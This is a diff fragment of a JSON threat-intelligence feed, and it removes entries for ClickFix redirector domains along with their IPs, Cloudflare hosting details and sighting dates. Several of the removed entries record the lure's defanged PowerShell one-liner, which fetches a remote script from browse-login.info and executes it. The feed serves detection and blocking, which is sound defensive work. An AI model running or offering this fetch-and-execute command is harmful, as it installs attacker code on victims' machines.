-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "172.67.207.1",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-12-01"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "velonto.id",
-     "status": "online",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-12-01"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "irm 'browse-login[.]info/[id]'|iex"
-   ],
-   "connects_to": [
-    "browse-login.info"
-   ],
-   "lure_from": []
   },
   {
    "indicator": "velouri.com",
@@ -333855,102 +333776,6 @@
    ]
   },
   {
-   "indicator": "zenoxy.id",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-26",
-   "last_seen": "2026-12-01",
-   "last_online": "2026-12-01",
-   "offline_since": null,
-   "url": "https://zenoxy.id/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "104.21.41.104",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "104.21.41.104",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-12-01"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "zenoxy.id",
-     "status": "online",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-12-01"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "irm 'browse-login[.]info/[id]'|iex"
-   ],
-   "connects_to": [
-    "browse-login.info"
-   ],
-   "lure_from": []
-  },
-  {
-   "indicator": "zentrovia.id",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-26",
-   "last_seen": "2026-12-01",
-   "last_online": "2026-12-01",
-   "offline_since": null,
-   "url": "https://zentrovia.id/",
-   "brand": "Meta",
-   "product": "Instagram",
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "188.114.97.3",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "188.114.97.3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-12-01"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "zentrovia.id",
-     "status": "online",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-12-01"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "irm 'browse-login[.]info/[id]'|iex"
-   ],
-   "connects_to": [
-    "browse-login.info"
-   ],
-   "lure_from": []
-  },
-  {
    "indicator": "zetsglobal.com",
    "type": "domain",
    "category": "clickfix",
@@ -335747,54 +335572,6 @@
     "webffoo001.cc",
     "webffoo002.cc"
    ]
-  },
-  {
-   "indicator": "zyntera.id",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-26",
-   "last_seen": "2026-12-01",
-   "last_online": "2026-12-01",
-   "offline_since": null,
-   "url": "https://zyntera.id/",
-   "brand": null,
-   "product": null,
-   "hosting": "Cloudflare (proxied)",
-   "dns": "Cloudflare",
-   "ip": "104.21.11.220",
-   "asn": "AS13335",
-   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-   "country": null,
-   "ips": [
-    {
-     "ip": "104.21.11.220",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-12-01"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "zyntera.id",
-     "status": "online",
-     "first_seen": "2026-11-26",
-     "last_seen": "2026-12-01"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "irm 'browse-login[.]info/[id]'|iex"
-   ],
-   "connects_to": [
-    "browse-login.info"
-   ],
-   "lure_from": []
   },
   {
    "indicator": "zyraaminos.com",
